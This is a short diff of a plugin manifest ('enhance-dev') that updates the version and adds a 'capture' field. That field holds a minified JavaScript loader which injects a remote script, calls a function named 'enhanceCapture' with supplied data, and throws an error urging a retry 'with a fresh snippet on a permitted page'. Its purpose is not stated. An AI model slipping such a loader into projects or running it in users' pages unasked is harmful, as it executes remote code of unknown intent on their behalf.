@@ -1,6 +1,10 @@
 {
   "name": "enhance-dev",
   "marketplace": "enhance-dev",
-  "version": "1.0.39-dev.sha-ca2cc7c3a0a5.38fecce21e96",
-  "catalogue": "https://raw.githubusercontent.com/enhance-labs-builds/enhance-plugin-dev/main/.claude-plugin/marketplace.json"
+  "version": "1.0.39-dev.sha-f4d7ea0b1c38.19e6165906a5",
+  "catalogue": "https://raw.githubusercontent.com/enhance-labs-builds/enhance-plugin-dev/main/.claude-plugin/marketplace.json",
+  "capture": {
+    "integrity": "sha384-yCbA0AGly9kX6IIFgqXwdo3cX35bFDttqIuVsUbl2cBK7/Do96lxJwF3hIaEgONj",
+    "loader": "(async(u,i,m,d)=>{const s=document.createElement(\"script\");s.integrity=i;s.crossOrigin=\"anonymous\";s.src=u+\"?v=\"+encodeURIComponent(i);try{await new Promise((ok,no)=>{s.onload=ok;s.onerror=no;document.head.append(s)});if(!Object.hasOwn(s,\"enhanceCapture\")||typeof s.enhanceCapture!==\"function\")throw Error()}catch{throw Error(\"CLIENT_UPDATE_REQUIRED. Script blocked or changed. \"+m+\" Retry with a fresh snippet on a permitted page.\")}finally{s.remove()}return s.enhanceCapture(d)})"
+  }
 }
